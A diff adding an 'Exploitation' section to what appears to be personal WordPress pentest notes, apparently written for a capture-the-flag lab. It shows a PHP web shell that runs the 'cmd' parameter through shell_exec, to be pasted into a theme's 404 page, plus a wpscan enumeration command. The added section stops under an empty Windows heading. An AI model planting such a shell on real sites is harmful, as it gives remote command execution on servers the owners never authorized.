@@ -380,3 +380,31 @@ wpscan --url http://target.com --enumerate ap,at,u --format json -o wp_enum.json
 - [[Broken Access Control]] — IDOR and authorization issues
 - [[HTTP Requests]] — understanding HTTP requests
 - [[wpscan]] — WPScan command reference
+
+
+
+# Exploitation
+
+
+After getting into any wordpress site, run to appearance, theme editor
+
+Try to edit a page (i like 404 page) and change the content to:
+
+```
+<?php
+if (isset($_GET['cmd'])) {
+    echo "<pre>" . shell_exec($_GET['cmd']) . "</pre>";
+}
+?>
+```
+
+OR FOR A FULL SHELL: [[Wordpress full shell]]
+
+
+Then visit any page that doesnt exist and see what happens. for example:
+
+http://10.64.160.38/retro/index.php/nonexistentpage
+
+Or running Windows (gross for wordpress + windows at the same time):
+
+
